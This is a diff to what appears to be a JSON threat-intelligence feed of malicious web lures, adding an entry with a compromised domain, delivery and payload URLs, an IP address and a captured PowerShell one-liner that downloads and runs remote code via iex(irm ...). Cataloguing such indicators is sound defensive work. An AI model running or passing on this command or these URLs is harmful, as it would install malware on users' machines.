@@ -1,5 +1,31 @@
 [
   {
+    "UrlDomain": "www.daztech-intl.com",
+    "DeliveryUrl": [
+      "ballardinteractive.com"
+    ],
+    "PayloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "IP": [
+      "72.167.204.24"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxkjtmiv07c70omlzt30433v",
+    "ScannedAt": "2026-12-12T15:07:25.458000+00:00"
+  },
+  {
     "UrlDomain": "www.jscsecurity.com.my",
     "DeliveryUrl": [
       "ballardinteractive.com"
